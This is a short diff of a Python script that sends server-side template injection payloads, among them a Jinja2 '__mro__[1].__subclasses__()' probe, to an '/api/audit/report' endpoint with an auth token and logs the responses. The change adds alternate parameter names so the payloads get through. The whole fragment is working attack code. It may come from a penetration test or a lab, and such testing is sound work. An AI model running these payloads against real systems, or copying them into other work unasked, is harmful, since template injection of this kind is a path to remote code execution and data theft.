@@ -32,7 +32,7 @@ try:
       'SUBCLASSES': "{{ ().__class__.__mro__[1].__subclasses__() }}",
     }
     for name,tpl in payloads.items():
-        s,b=req('POST','/api/audit/report',{'document_id':docid,'template':tpl,'output_format':'text'},token=token)
+        s,b=req('POST','/api/audit/report',{'documentId':docid,'document_id':docid,'template':tpl,'output_format':'text','format':'text'},token=token)
         log('PAYLOAD '+name, str(s)+' '+b[:2000])
 except Exception:
     out.append('FATAL '+traceback.format_exc())
